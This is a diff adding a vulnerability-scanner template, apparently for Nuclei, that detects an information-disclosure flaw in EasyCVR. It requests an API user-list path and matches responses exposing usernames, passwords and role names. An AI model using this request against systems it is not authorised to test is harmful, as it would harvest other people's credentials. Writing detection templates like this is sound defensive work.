@@ -1,0 +1,30 @@
+id: easycvr-user-info-disclosure
+info:
+  name: EasyCVR User - Information Disclosure
+  severity: medium
+  tags:
+  - exposure
+  - easycvr
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/api/v1/userlist?pageindex=0&pagesize=10'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - 'Username":'
+    - 'Password":'
+    - 'count":'
+    - 'RoleName":'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
